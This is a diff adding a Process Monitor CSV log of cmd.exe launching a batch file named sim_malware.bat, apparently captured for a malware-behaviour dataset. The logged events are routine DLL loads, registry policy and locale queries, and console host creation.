@@ -1,0 +1,430 @@
+﻿Time of Day,Process Name,PID,Operation,Path,Result,Detail
+48:09.8,cmd.exe,2184,Process Start,,SUCCESS,"Parent PID: 3088, Command line: C:\Windows\system32\cmd.exe /c """"C:\Dataset\sim_malware.bat"" "", Current directory: C:\Dataset\, Environment: ;	ALLUSERSPROFILE=C:\ProgramData;	APPDATA=C:\Users\acer\AppData\Roaming;	CommonProgramFiles=C:\Program Files\Common Files;	CommonProgramFiles(x86)=C:\Program Files (x86)\Common Files;	CommonProgramW6432=C:\Program Files\Common Files;	COMPUTERNAME=WIN-1UP4OOGDJLH;	ComSpec=C:\Windows\system32\cmd.exe;	FPS_BROWSER_APP_PROFILE_STRING=Internet Explorer;	FPS_BROWSER_USER_PROFILE_STRING=Default;	HOMEDRIVE=C:;	HOMEPATH=\Users\acer;	LOCALAPPDATA=C:\Users\acer\AppData\Local;	LOGONSERVER=\\WIN-1UP4OOGDJLH;	NUMBER_OF_PROCESSORS=2;	OS=Windows_NT;	Path=C:\Windows\system32;C:\Windows;C:\Windows\System32\Wbem;C:\Windows\System32\WindowsPowerShell\v1.0\;C:\Users\acer\AppData\Local\Microsoft\WindowsApps;;	PATHEXT=.COM;.EXE;.BAT;.CMD;.VBS;.VBE;.JS;.JSE;.WSF;.WSH;.MSC;	PROCESSOR_ARCHITECTURE=AMD64;	PROCESSOR_IDENTIFIER=Intel64 Family 6 Model 186 Stepping 2, GenuineIntel;	PROCESSOR_LEVEL=6;	PROCESSOR_REVISION=ba02;	ProgramData=C:\ProgramData;	ProgramFiles=C:\Program Files;	ProgramFiles(x86)=C:\Program Files (x86);	ProgramW6432=C:\Program Files;	PSModulePath=C:\Program Files\WindowsPowerShell\Modules;C:\Windows\system32\WindowsPowerShell\v1.0\Modules;	PUBLIC=C:\Users\Public;	SESSIONNAME=Console;	SystemDrive=C:;	SystemRoot=C:\Windows;	TEMP=C:\Users\acer\AppData\Local\Temp;	TMP=C:\Users\acer\AppData\Local\Temp;	USERDOMAIN=WIN-1UP4OOGDJLH;	USERDOMAIN_ROAMINGPROFILE=WIN-1UP4OOGDJLH;	USERNAME=acer;	USERPROFILE=C:\Users\acer;	windir=C:\Windows"
+48:09.8,cmd.exe,2184,Thread Create,,SUCCESS,Thread ID: 5008
+48:09.8,cmd.exe,2184,Load Image,C:\Windows\System32\cmd.exe,SUCCESS,"Image Base: 0x7ff77ddd0000, Image Size: 0x59000"
+48:09.8,cmd.exe,2184,Load Image,C:\Windows\System32\ntdll.dll,SUCCESS,"Image Base: 0x7ff89de70000, Image Size: 0x1d1000"
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Segment Heap,REPARSE,Desired Access: Query Value
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Session Manager\Segment Heap,NAME NOT FOUND,Desired Access: Query Value
+48:09.8,cmd.exe,2184,CreateFile,C:\Dataset,SUCCESS,"Desired Access: Execute/Traverse, Synchronize, Disposition: Open, Options: Directory, Synchronous IO Non-Alert, Attributes: n/a, ShareMode: Read, Write, AllocationSize: n/a, OpenResult: Opened"
+48:09.8,cmd.exe,2184,Load Image,C:\Windows\System32\kernel32.dll,SUCCESS,"Image Base: 0x7ff89d930000, Image Size: 0xab000"
+48:09.8,cmd.exe,2184,Load Image,C:\Windows\System32\KernelBase.dll,SUCCESS,"Image Base: 0x7ff89af20000, Image Size: 0x21d000"
+48:09.8,cmd.exe,2184,CreateFile,C:\Windows\System32\conhost.exe,SUCCESS,"Desired Access: Execute/Traverse, Synchronize, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Attributes: N, ShareMode: Read, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.8,cmd.exe,2184,CreateFileMapping,C:\Windows\System32\conhost.exe,FILE LOCKED WITH ONLY READERS,"SyncType: SyncTypeCreateSection, PageProtection: PAGE_EXECUTE"
+48:09.8,cmd.exe,2184,CreateFileMapping,C:\Windows\System32\conhost.exe,SUCCESS,SyncType: SyncTypeOther
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\Conhost.exe,NAME NOT FOUND,"Desired Access: Query Value, Enumerate Sub Keys"
+48:09.8,cmd.exe,2184,QuerySecurityFile,C:\Windows\System32\conhost.exe,SUCCESS,Information: Label
+48:09.8,cmd.exe,2184,QuerySecurityFile,C:\Windows\System32\conhost.exe,SUCCESS,"Information: Owner, Group, DACL, SACL, Label, Process Trust Label"
+48:09.8,cmd.exe,2184,QueryNameInformationFile,C:\Windows\System32\conhost.exe,SUCCESS,Name: \Windows\System32\conhost.exe
+48:09.8,cmd.exe,2184,Process Create,C:\Windows\System32\Conhost.exe,SUCCESS,"PID: 4864, Command line: \??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1"
+48:09.8,cmd.exe,2184,CloseFile,C:\Windows\System32\conhost.exe,SUCCESS,
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\WMI\Security\05f95efe-7f75-49c7-a994-60a55cc09571,NAME NOT FOUND,Length: 524
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\SafeBoot\Option,REPARSE,"Desired Access: Query Value, Set Value"
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\SafeBoot\Option,NAME NOT FOUND,"Desired Access: Query Value, Set Value"
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Srp\GP\DLL,REPARSE,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Srp\GP\DLL,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers,SUCCESS,Desired Access: Query Value
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Policies\Microsoft\Windows\safer\codeidentifiers\TransparentEnabled,NAME NOT FOUND,Length: 80
+48:09.8,cmd.exe,2184,RegCloseKey,HKLM\SOFTWARE\Policies\Microsoft\Windows\safer\codeidentifiers,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers,NAME NOT FOUND,Desired Access: Query Value
+48:09.8,cmd.exe,2184,Load Image,C:\Windows\System32\msvcrt.dll,SUCCESS,"Image Base: 0x7ff89d890000, Image Size: 0x9e000"
+48:09.8,cmd.exe,2184,Thread Create,,SUCCESS,Thread ID: 2892
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\Sorting\Versions,REPARSE,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\Sorting\Versions,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\Nls\Sorting\Versions\(Default),SUCCESS,"Type: REG_SZ, Length: 18, Data: 0006020E"
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\SYSTEM\CurrentControlSet\Control\Session Manager,REPARSE,"Desired Access: Query Value, Enumerate Sub Keys"
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Session Manager,SUCCESS,"Desired Access: Query Value, Enumerate Sub Keys"
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\Session Manager\ResourcePolicies,NAME NOT FOUND,Length: 24
+48:09.8,cmd.exe,2184,RegCloseKey,HKLM\System\CurrentControlSet\Control\Session Manager,SUCCESS,
+48:09.8,cmd.exe,2184,QueryNameInformationFile,C:\Windows\System32\cmd.exe,SUCCESS,Name: \Windows\System32\cmd.exe
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: All Access"
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Control Panel\Desktop\MuiCached\MachineLanguageConfiguration,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\MUI\Settings,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: All Access"
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Control Panel\Desktop,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Control Panel\Desktop\LanguageConfiguration,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegEnumValue,HKCU\Control Panel\Desktop\LanguageConfiguration,NO MORE ENTRIES,"Index: 0, Length: 512"
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU\Control Panel\Desktop\LanguageConfiguration,SUCCESS,
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\MUI\Settings,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: All Access"
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Control Panel\Desktop,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Control Panel\Desktop,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\Control Panel\Desktop\PreferredUILanguages,NAME NOT FOUND,Length: 12
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU\Control Panel\Desktop,SUCCESS,
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\MUI\Settings,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: All Access"
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Control Panel\Desktop\MuiCached,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\Control Panel\Desktop\MuiCached\MachinePreferredUILanguages,BUFFER OVERFLOW,Length: 12
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\Control Panel\Desktop\MuiCached\MachinePreferredUILanguages,SUCCESS,"Type: REG_MULTI_SZ, Length: 12, Data: en-US"
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU\Control Panel\Desktop\MuiCached,SUCCESS,
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\MUI\Settings,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: All Access"
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Control Panel\Desktop,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Control Panel\Desktop,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\Control Panel\Desktop\PreferredUILanguages,NAME NOT FOUND,Length: 12
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU\Control Panel\Desktop,SUCCESS,
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\MUI\Settings,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: All Access"
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Control Panel\Desktop,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Control Panel\Desktop\LanguageConfiguration,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegEnumValue,HKCU\Control Panel\Desktop\LanguageConfiguration,NO MORE ENTRIES,"Index: 0, Length: 512"
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU\Control Panel\Desktop\LanguageConfiguration,SUCCESS,
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: All Access"
+48:09.8,cmd.exe,2184,RegQueryKey,HKCU,SUCCESS,"Query: HandleTags, HandleTags: 0x0"
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\System,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: Read"
+48:09.8,cmd.exe,2184,RegQueryKey,HKLM,SUCCESS,"Query: HandleTags, HandleTags: 0x0"
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Microsoft\Command Processor,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: Read"
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Microsoft\Command Processor\DisableUNCCheck,NAME NOT FOUND,Length: 144
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Microsoft\Command Processor\EnableExtensions,SUCCESS,"Type: REG_DWORD, Length: 4, Data: 1"
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Microsoft\Command Processor\DelayedExpansion,NAME NOT FOUND,Length: 144
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Microsoft\Command Processor\DefaultColor,SUCCESS,"Type: REG_DWORD, Length: 4, Data: 0"
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Microsoft\Command Processor\CompletionChar,SUCCESS,"Type: REG_DWORD, Length: 4, Data: 64"
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Microsoft\Command Processor\PathCompletionChar,SUCCESS,"Type: REG_DWORD, Length: 4, Data: 64"
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Microsoft\Command Processor\AutoRun,NAME NOT FOUND,Length: 144
+48:09.8,cmd.exe,2184,RegCloseKey,HKLM\SOFTWARE\Microsoft\Command Processor,SUCCESS,
+48:09.8,cmd.exe,2184,RegQueryKey,HKCU,SUCCESS,"Query: HandleTags, HandleTags: 0x0"
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Microsoft\Command Processor,SUCCESS,"Desired Access: Maximum Allowed, Granted Access: All Access"
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\SOFTWARE\Microsoft\Command Processor\DisableUNCCheck,NAME NOT FOUND,Length: 144
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\SOFTWARE\Microsoft\Command Processor\EnableExtensions,SUCCESS,"Type: REG_DWORD, Length: 4, Data: 1"
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\SOFTWARE\Microsoft\Command Processor\DelayedExpansion,NAME NOT FOUND,Length: 144
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\SOFTWARE\Microsoft\Command Processor\DefaultColor,SUCCESS,"Type: REG_DWORD, Length: 4, Data: 0"
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\SOFTWARE\Microsoft\Command Processor\CompletionChar,SUCCESS,"Type: REG_DWORD, Length: 4, Data: 9"
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\SOFTWARE\Microsoft\Command Processor\PathCompletionChar,SUCCESS,"Type: REG_DWORD, Length: 4, Data: 9"
+48:09.8,cmd.exe,2184,RegQueryValue,HKCU\SOFTWARE\Microsoft\Command Processor\AutoRun,NAME NOT FOUND,Length: 144
+48:09.8,cmd.exe,2184,RegCloseKey,HKCU\SOFTWARE\Microsoft\Command Processor,SUCCESS,
+48:09.8,cmd.exe,2184,CreateFile,C:\Dataset,SUCCESS,"Desired Access: Read Attributes, Disposition: Open, Options: Open Reparse Point, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.8,cmd.exe,2184,QueryBasicInformationFile,C:\Dataset,SUCCESS,"CreationTime: 10/11/2026 11:12:51 PM, LastAccessTime: 11/12/2026 5:12:30 PM, LastWriteTime: 11/12/2026 5:12:30 PM, ChangeTime: 11/12/2026 5:12:30 PM, FileAttributes: D"
+48:09.8,cmd.exe,2184,CloseFile,C:\Dataset,SUCCESS,
+48:09.8,cmd.exe,2184,CreateFile,C:\,SUCCESS,"Desired Access: Read Data/List Directory, Synchronize, Disposition: Open, Options: Directory, Synchronous IO Non-Alert, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.8,cmd.exe,2184,QueryDirectory,C:\Dataset,SUCCESS,"FileInformationClass: FileBothDirectoryInformation, Filter: Dataset, 2: Dataset"
+48:09.8,cmd.exe,2184,CloseFile,C:\,SUCCESS,
+48:09.8,cmd.exe,2184,CreateFile,C:\Dataset,SUCCESS,"Desired Access: Read Attributes, Disposition: Open, Options: Open Reparse Point, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.8,cmd.exe,2184,QueryBasicInformationFile,C:\Dataset,SUCCESS,"CreationTime: 10/11/2026 11:12:51 PM, LastAccessTime: 11/12/2026 5:12:30 PM, LastWriteTime: 11/12/2026 5:12:30 PM, ChangeTime: 11/12/2026 5:12:30 PM, FileAttributes: D"
+48:09.8,cmd.exe,2184,CloseFile,C:\Dataset,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\CustomLocale,REPARSE,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\CustomLocale,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\Nls\CustomLocale\en-US,NAME NOT FOUND,Length: 532
+48:09.8,cmd.exe,2184,RegCloseKey,HKLM\System\CurrentControlSet\Control\Nls\CustomLocale,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\ExtendedLocale,REPARSE,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\ExtendedLocale,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\Nls\ExtendedLocale\en-US,NAME NOT FOUND,Length: 532
+48:09.8,cmd.exe,2184,RegCloseKey,HKLM\System\CurrentControlSet\Control\Nls\ExtendedLocale,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\Locale,REPARSE,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\Locale,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\Locale\Alternate Sorts,REPARSE,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\Locale\Alternate Sorts,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\Language Groups,REPARSE,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Nls\Language Groups,SUCCESS,Desired Access: Read
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\Nls\Locale\00000409,SUCCESS,"Type: REG_SZ, Length: 4, Data: 1"
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\Nls\Language Groups\1,SUCCESS,"Type: REG_SZ, Length: 4, Data: 1"
+48:09.8,cmd.exe,2184,CreateFile,"C:\Dataset\""C:\Dataset\sim_malware.bat""",NAME INVALID,"Desired Access: Read Attributes, Disposition: Open, Options: Open Reparse Point, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a"
+48:09.8,cmd.exe,2184,CreateFile,C:\Dataset,SUCCESS,"Desired Access: Read Data/List Directory, Synchronize, Disposition: Open, Options: Directory, Synchronous IO Non-Alert, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.8,cmd.exe,2184,QueryDirectory,C:\Dataset\sim_malware.bat,SUCCESS,"FileInformationClass: FileFullDirectoryInformation, Filter: sim_malware.bat, 2: sim_malware.bat"
+48:09.8,cmd.exe,2184,CloseFile,C:\Dataset,SUCCESS,
+48:09.8,cmd.exe,2184,CreateFile,C:\Windows\System32\cmdext.dll,SUCCESS,"Desired Access: Read Attributes, Disposition: Open, Options: Open Reparse Point, Attributes: n/a, ShareMode: Read, Write, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.8,cmd.exe,2184,QueryBasicInformationFile,C:\Windows\System32\cmdext.dll,SUCCESS,"CreationTime: 7/16/2016 8:18:32 PM, LastAccessTime: 7/16/2016 8:18:32 PM, LastWriteTime: 7/16/2016 8:18:32 PM, ChangeTime: 9/16/2026 10:06:58 AM, FileAttributes: A"
+48:09.8,cmd.exe,2184,CloseFile,C:\Windows\System32\cmdext.dll,SUCCESS,
+48:09.8,cmd.exe,2184,CreateFile,C:\Windows\System32\cmdext.dll,SUCCESS,"Desired Access: Read Data/List Directory, Execute/Traverse, Synchronize, Disposition: Open, Options: Synchronous IO Non-Alert, Non-Directory File, Attributes: n/a, ShareMode: Read, Delete, AllocationSize: n/a, OpenResult: Opened"
+48:09.8,cmd.exe,2184,CreateFileMapping,C:\Windows\System32\cmdext.dll,FILE LOCKED WITH ONLY READERS,"SyncType: SyncTypeCreateSection, PageProtection: PAGE_EXECUTE"
+48:09.8,cmd.exe,2184,CreateFileMapping,C:\Windows\System32\cmdext.dll,SUCCESS,SyncType: SyncTypeOther
+48:09.8,cmd.exe,2184,Load Image,C:\Windows\System32\cmdext.dll,SUCCESS,"Image Base: 0x7ff897680000, Image Size: 0xa000"
+48:09.8,cmd.exe,2184,CloseFile,C:\Windows\System32\cmdext.dll,SUCCESS,
+48:09.8,cmd.exe,2184,Load Image,C:\Windows\System32\advapi32.dll,SUCCESS,"Image Base: 0x7ff89b9f0000, Image Size: 0xa2000"
+48:09.8,cmd.exe,2184,Load Image,C:\Windows\System32\sechost.dll,SUCCESS,"Image Base: 0x7ff89d9e0000, Image Size: 0x59000"
+48:09.8,cmd.exe,2184,Load Image,C:\Windows\System32\rpcrt4.dll,SUCCESS,"Image Base: 0x7ff89bb00000, Image Size: 0x121000"
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\LevelObjects,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers,SUCCESS,Desired Access: Query Value
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\SOFTWARE\Policies\Microsoft\Windows\safer\codeidentifiers\Levels,NAME NOT FOUND,Length: 536
+48:09.8,cmd.exe,2184,RegCloseKey,HKLM\SOFTWARE\Policies\Microsoft\Windows\safer\codeidentifiers,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\SYSTEM\CurrentControlSet\Control\Session Manager,REPARSE,"Desired Access: Query Value, Enumerate Sub Keys"
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\System\CurrentControlSet\Control\Session Manager,SUCCESS,"Desired Access: Query Value, Enumerate Sub Keys"
+48:09.8,cmd.exe,2184,RegQueryValue,HKLM\System\CurrentControlSet\Control\Session Manager\ResourcePolicies,NAME NOT FOUND,Length: 24
+48:09.8,cmd.exe,2184,RegCloseKey,HKLM\System\CurrentControlSet\Control\Session Manager,SUCCESS,
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\0\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\0\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\0\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\4096\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\4096\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\4096\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\65536\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\65536\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\65536\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\131072\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\131072\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\131072\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\262144\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\262144\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\262144\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\0\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\0\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\0\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\4096\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\4096\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\4096\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\65536\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\65536\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\65536\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\131072\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\131072\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\131072\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\262144\Paths,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\262144\Hashes,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKCU\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers\262144\UrlZones,NAME NOT FOUND,Desired Access: Read
+48:09.8,cmd.exe,2184,RegOpenKey,HKLM\Software\Policies\Microsoft\Windows\Safer\CodeIdentifiers,SUCCESS,Desired Access: Read
